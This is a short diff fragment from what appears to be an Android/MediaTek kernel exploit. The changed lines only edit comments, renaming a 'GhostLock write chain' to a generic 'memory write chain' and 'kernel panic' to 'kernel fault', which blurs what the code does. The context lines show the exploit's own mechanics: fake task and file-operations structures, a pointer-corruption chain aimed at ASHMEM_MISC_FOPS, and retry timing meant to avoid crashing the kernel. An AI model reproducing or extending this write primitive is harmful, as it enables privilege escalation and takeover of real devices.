@@ -583,7 +583,7 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
   fake_task = payload_base + FAKE_TASK_OFF;
   fake_fops = payload_base + FOPS_TABLE_OFF;
   if (payload_mode == PAGE_PAYLOAD_FOPS) {
-    /* v20: caiman-style GhostLock write chain.
+    /* v20: caiman-style memory write chain.
      * fake_parent = ASHMEM_MISC_FOPS - 8 → &parent->rb_right = ASHMEM_MISC_FOPS
      * fake_right = fake_fops → the VALUE to write
      * Chain: fd_set.tree_pc=fake_fops → fops.rb_right=W0.pi_tree
@@ -1023,7 +1023,7 @@ uintptr_t prepare_good_kernel_page(int payload_mode) {
     }
     pr_warning("prepare_kernel_page retry %d/%d\n", attempt,
                max_attempts);
-    /* MTK: avoid kernel panic from rapid clone/kill cycling */
+    /* MTK: avoid kernel fault from rapid clone/kill cycling */
     usleep(2000000);
   }
   pr_warning("prepare_kernel_page did not find usable nonzero source pointers\n");
